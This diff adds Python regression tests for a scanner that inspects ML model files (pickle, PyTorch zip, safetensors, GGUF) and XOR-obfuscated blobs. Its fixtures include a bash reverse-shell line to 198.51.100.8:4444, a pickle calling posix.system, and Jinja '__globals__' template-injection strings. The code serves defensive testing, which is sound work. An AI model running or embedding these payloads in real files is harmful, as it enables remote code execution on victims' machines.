@@ -281,5 +281,76 @@ class TestSubjectiveLogicAndPlainEnglish(unittest.TestCase):
             self.assertIn(marker, txt)
 
 
+class TestBlueHardeningRegressions(unittest.TestCase):
+    """Regression coverage for RC-02, RC-07, RC-09, RC-10, RC-11, and RC-12."""
+
+    def test_rc02_structured_json_and_csv_zero_xor_fp(self) -> None:
+        json_blob = json.dumps(
+            [{"id": i, "service": "hearthav", "status": "ok", "ts": f"2026-12-27T10:00:{i:02d}Z"} for i in range(40)],
+            indent=2,
+        ).encode("utf-8")
+        csv_blob = (
+            "timestamp,host,status,latency_ms,bytes\n"
+            + "".join(f"2026-12-27T10:00:{i:02d}Z,node-{i % 4},200,{10 + i},{1024 + i * 7}\n" for i in range(40))
+        ).encode("utf-8")
+        self.assertFalse(rules.detect_repeating_xor(json_blob)["detected"])
+        self.assertFalse(rules.detect_repeating_xor(csv_blob)["detected"])
+
+    def test_rc12_xor_elf_nop_sled_and_ascii_case_flip(self) -> None:
+        elf = _make_minimal_elf(b"\x90" * 3072)
+        elf_key = b"\x5a\xa5\x33\xcc\x17\x88\x42"
+        elf_ct = bytes(b ^ elf_key[i % len(elf_key)] for i, b in enumerate(elf))
+        exr = rules.detect_repeating_xor(elf_ct)
+        self.assertTrue(exr["detected"])
+        self.assertTrue(exr["magic_match"])
+
+        alpha = (b"import os socket subprocess def run session target host port connect exec shell " * 25)
+        cf_key = b"\x20\x00\x20\x00\x00\x20\x00"
+        cf_ct = bytes(b ^ cf_key[i % len(cf_key)] for i, b in enumerate(alpha))
+        self.assertTrue(rules.detect_repeating_xor(cf_ct)["detected"])
+
+    def test_rc07_pickle_memo_saturation_fails_closed(self) -> None:
+        parts = [b"\x80\x04"]
+        for i in range(rules.PICKLE_MAX_MEMO + 10):
+            parts.append(b"K\x01r" + struct.pack("<I", i) + b"0")
+        parts.append(b".")
+        res = rules.audit_pickle_bytes(b"".join(parts))
+        self.assertTrue(res["threat"])
+        self.assertIn("pickle.memo_limit_exceeded", res["findings"])
+
+    def test_rc09_pytorch_zip_inspects_disguised_non_pkl_member(self) -> None:
+        evil_pkl = b"\x80\x04cposix\nsystem\n\x8c\x07echo hi\x85R."
+        buf = io.BytesIO()
+        with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_STORED) as zf:
+            zf.writestr("archive/weights.state", evil_pkl)
+        res = rules.audit_pytorch_zip(buf.getvalue())
+        self.assertTrue(res["threat"])
+        self.assertTrue(any("weights.state" in f for f in res["findings"]))
+
+    def test_rc10_safetensors_trailing_unreferenced_payload(self) -> None:
+        raw_tensor = b"\x00" * 32
+        trailer = b"bash -i >& /dev/tcp/198.51.100.8/4444 0>&1\n"
+        st_bad = _make_safetensors({"w1": {"dtype": "F32", "shape": [8], "data_offsets": [0, 32]}}, raw_tensor + trailer)
+        res = rules.audit_safetensors_bytes(st_bad)
+        self.assertTrue(res["threat"])
+        self.assertTrue(any(f.startswith("safetensors.trailing_unreferenced_data:") for f in res["findings"]))
+
+        st_ok = _make_safetensors({"w1": {"dtype": "F32", "shape": [8], "data_offsets": [0, 32]}}, raw_tensor + b"\x00" * 8)
+        self.assertFalse(rules.audit_safetensors_bytes(st_ok)["threat"])
+
+    def test_rc11_gguf_long_jinja_hex_escape_and_array_idx_260(self) -> None:
+        long_expr = "{{ " + ("' ' + " * 120) + "''['\\x5f\\x5fglobals\\x5f\\x5f'] }}"
+        g_long = _make_gguf(3, [("tokenizer.chat_template", long_expr)])
+        self.assertTrue(rules.audit_gguf_bytes(g_long)["threat"])
+
+        parts = [b"GGUF" + struct.pack("<IQQ", 3, 0, 1)]
+        kb = b"tokenizer.chat_templates"
+        parts.append(struct.pack("<Q", len(kb)) + kb + struct.pack("<IIQ", 9, 8, 270))
+        for i in range(270):
+            vb = (b"{{ cycler.__init__.__globals__ }}" if i == 260 else b"ok")
+            parts.append(struct.pack("<Q", len(vb)) + vb)
+        self.assertTrue(rules.audit_gguf_bytes(b"".join(parts))["threat"])
+
+
 if __name__ == "__main__":
     unittest.main()
